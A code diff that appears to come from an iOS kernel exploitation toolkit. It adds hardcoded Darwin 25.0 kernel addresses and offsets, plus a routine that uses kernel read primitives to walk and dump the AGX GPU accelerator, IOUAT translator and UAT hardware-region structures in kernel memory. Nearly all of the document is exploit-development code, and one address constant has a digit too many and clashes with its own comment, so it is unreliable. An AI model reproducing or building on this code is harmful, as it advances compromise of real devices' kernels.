@@ -40,6 +40,33 @@ final class AGXUATProbe {
         static let featureFlag: UInt64       = 0xfffffff00ab0d0f0
         static let acceleratorHolderOff: UInt64 = 0x2e8
         static let holderTranslatorOff: UInt64 = 0x18
+
+        // Symbols recovered from the 25.0 (Darwin 25.0.0 / xnu-12377.2.9)
+        // kernelcache with `ipsw kernel symbolicate`:
+        //   IOUnifiedAddressTranslator::init(task*, IOService*, ppl_iommu_state*)
+        //     @ 0xfffffff008753c04   (instance vtable 0xfffffff007ae94d0)
+        //   registerTaskForService(task*, IOService*) @ 0xfffffff0087544ac
+        //   getFirmwareAddressSpaceHandle()           @ 0xfffffff008755fc8
+        //   getPageTableEntry(va)                     @ 0xfffffff0087548b8
+        //   getPageTablePhysicalBaseAddress(ttbr)     @ 0xfffffff008754a28
+        // init() stores the ppl_iommu_state at this+0x20; the per-task object
+        // lives in the AGXUATMux at AGXAccelerator+0x2e8 (+0x10 or +0x18).
+        static let iouatVTable: UInt64       = 0xfffffff007ae94d0
+        // IOUAT global: +0x00 status (==1 enabled), +0x08 mode,
+        // +0x10 debug byte, +0x28 firmware IOUAT handle.
+        static let iouatGlobal: UInt64       = 0xfffffff00aa7b738
+        // The four kernel-mapped 16 KB hardware regions, set by IOUAT::init:
+        // +0x08 gfx-shared, +0x10 gfx-shared-l2, +0x18 TTBAT/gpu-region,
+        // +0x20 gfx-handoff. The relocations are +0xbb8..+0xbd0 from 0xaa4a000.
+        static let uatRegionGlobals: UInt64  = 0xfffffff00aa4a0bb8
+        static let iouatOffPPLState: UInt64  = 0x20
+        static let iouatOffLock: UInt64      = 0x28
+        static let iouatOffFlags: UInt64     = 0x30
+        static let iouatOffFwBuf: UInt64     = 0x38
+        static let iouatOffReleaseArr: UInt64 = 0x548
+        static let iouatOffPPLObj: UInt64    = 0x550
+        static let iouatOffAux: UInt64       = 0x558
+        static let iouatOffCtx: UInt64       = 0x560
         static let markerA: UInt32           = 0xA6C0FFEE
         static let markerB: UInt32           = 0xB6C0FFEE
     }
@@ -157,6 +184,7 @@ final class AGXUATProbe {
         if diagnosticsOnly {
             dumpTaskFields()
             agxTransport()
+            agxObjectGraph(vaA: vaA, vaB: vaB)
             emit("DIAG: done")
             return
         }
@@ -324,6 +352,123 @@ final class AGXUATProbe {
             }
         }
         agx_close(ac)
+    }
+
+    /// Symbols-derived object graph, read-only.
+    ///
+    /// On this boot the accelerator's device-init branch takes the
+    /// `flag bit0 == 1` path, so `AGXAccelerator+0x2e8` holds an AGXUATMux
+    /// whose `+0x10` is the IOUAT handle (not `+0x18`, which is the
+    /// AGX-kext translator that is only built when the flag is 0).
+    ///
+    /// It then reads the IOUAT global and the four kernel-mapped 16 KB UAT
+    /// hardware regions (gfx-shared, gfx-shared-l2, TTBAT/gpu-region,
+    /// gfx-handoff). No writes.
+    private func agxObjectGraph(vaA: UInt64, vaB: UInt64) {
+        let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
+        let iouatVT = (K.iouatVTable &+ slide) & K.ptrMask
+        emit(String(format: "OBJ: expected IOUAT vptr masked=0x%llx", iouatVT))
+
+        // 1) IOUAT global
+        let g = K.iouatGlobal &+ slide
+        let status = UInt64(kread32(g))
+        let mode = kread64(g &+ 8)
+        let dbg = UInt64(kread8(g &+ 0x10))
+        let p18 = ds_kreadptr(g &+ 0x18)
+        let p20 = ds_kreadptr(g &+ 0x20)
+        let fw = ds_kreadptr(g &+ 0x28)
+        emit(String(format: "OBJ: iouat_global @0x%llx status=%llu mode=0x%llx dbg=%llu +0x18=0x%llx +0x20=0x%llx fwIOUAT=0x%llx",
+                    g, status, mode, dbg, p18, p20, fw))
+        if isKernelPtr(fw) { dumpWords(fw, 0x80, label: "fwIOUAT") }
+
+        // 2) AGXAccelerator IOService -> +0x2e8 -> mux
+        guard loadIOKit(), let matching = "AGXAccelerator".withCString({ ioServiceMatching?($0) }) else {
+            emit("OBJ: IOKit unavailable")
+            return
+        }
+        let service = ioServiceGetMatchingService?(0, matching) ?? 0
+        emit(String(format: "OBJ: AGXAccelerator service=0x%x", service))
+        guard service != 0 else { return }
+        let task = ds_get_our_task()
+        guard isKernelPtr(task) else { emit("OBJ: bad task"); return }
+        let accel = task_get_ipc_port_kobject(task, service)
+        emit(String(format: "OBJ: accelerator kobject=0x%llx", accel))
+        guard isKernelPtr(accel) else { return }
+
+        let mux = ds_kreadptr(accel &+ K.acceleratorHolderOff)
+        emit(String(format: "OBJ: mux(+0x2e8)=0x%llx", mux))
+        guard isKernelPtr(mux) else { return }
+        let muxRaw = kread64(mux)
+        emit(String(format: "OBJ: mux vptr=0x%llx masked=0x%llx", muxRaw, muxRaw & K.ptrMask))
+        dumpWords(mux, 0x40, label: "mux")
+
+        for (tag, off) in [("mux+0x10", UInt64(0x10)), ("mux+0x18", UInt64(0x18))] {
+            let p = ds_kreadptr(mux &+ off)
+            emit(String(format: "OBJ: %@=0x%llx", tag, p))
+            guard isKernelPtr(p) else { continue }
+            let raw = kread64(p)
+            let masked = raw & K.ptrMask
+            emit(String(format: "OBJ: %@ vptr=0x%llx masked=0x%llx %@", tag, raw, masked,
+                        masked == iouatVT ? "IOUAT" : (masked == expectedTranslator(slide) ? "AGXTRANSLATOR" : "")))
+            dumpWords(p, 0x40, label: tag)
+            if masked == iouatVT {
+                dumpIOUAT(p)
+            }
+        }
+
+        // 3) kernel-mapped UAT hardware regions
+        for i in 0..<4 {
+            let gp = K.uatRegionGlobals &+ slide &+ UInt64(i * 8)
+            let va = kread64(gp)
+            emit(String(format: "OBJ: uat_region[%d] @0x%llx = 0x%llx", i, gp, va))
+            if isKernelPtr(va) {
+                dumpWords(va, 0x40, label: "region[\(i)]")
+            }
+        }
+
+        // 4) index math for the known GPU VAs
+        for (tag, va) in [("A", vaA), ("B", vaB), ("F1", UInt64(0x1_5000_0000))] {
+            if va == 0 { continue }
+            let ttbr = (va >> 39) & 1
+            let pc = (va >> 36) & 7
+            let pd = (va >> 25) & 0x7ff
+            let pt = (va >> 14) & 0x7ff
+            emit(String(format: "OBJ: %@ va=0x%llx ttbr=%llu pc=%llu pd=%llu pt=%llu",
+                        tag, va, ttbr, pc, pd, pt))
+        }
+    }
+
+    private func expectedTranslator(_ slide: UInt64) -> UInt64 {
+        (K.translatorVTable &+ slide) & K.ptrMask
+    }
+
+    private func dumpWords(_ addr: UInt64, _ len: Int, label: String) {
+        guard isKernelPtr(addr) else { emit("\(label): not kernel"); return }
+        var d = ""
+        var off = 0
+        while off < len {
+            d += String(format: " %llx", kread64(addr &+ UInt64(off)))
+            off += 8
+        }
+        emit("\(label):\(d)")
+    }
+
+    private func dumpIOUAT(_ o: UInt64) {
+        let ppl = ds_kreadptr(o &+ K.iouatOffPPLState)
+        let lock = ds_kreadptr(o &+ K.iouatOffLock)
+        let flags = UInt64(kread8(o &+ K.iouatOffFlags))
+        let fwbuf = ds_kreadptr(o &+ K.iouatOffFwBuf)
+        let p548 = ds_kreadptr(o &+ K.iouatOffReleaseArr)
+        let p550 = ds_kreadptr(o &+ K.iouatOffPPLObj)
+        let p558 = ds_kreadptr(o &+ K.iouatOffAux)
+        let p560 = ds_kreadptr(o &+ K.iouatOffCtx)
+        emit(String(format: "IOUAT: ppl(+0x20)=0x%llx lock(+0x28)=0x%llx flags(+0x30)=%llu fwbuf(+0x38)=0x%llx",
+                    ppl, lock, flags, fwbuf))
+        emit(String(format: "IOUAT: +0x548=0x%llx +0x550=0x%llx +0x558=0x%llx +0x560=0x%llx",
+                    p548, p550, p558, p560))
+        if isKernelPtr(ppl) { dumpWords(ppl, 0x60, label: "IOUAT.ppl") }
+        if isKernelPtr(p550) { dumpWords(p550, 0x60, label: "IOUAT.550") }
+        if isKernelPtr(p560) { dumpWords(p560, 0x60, label: "IOUAT.560") }
     }
 
     private func diagnosticTargeted() {
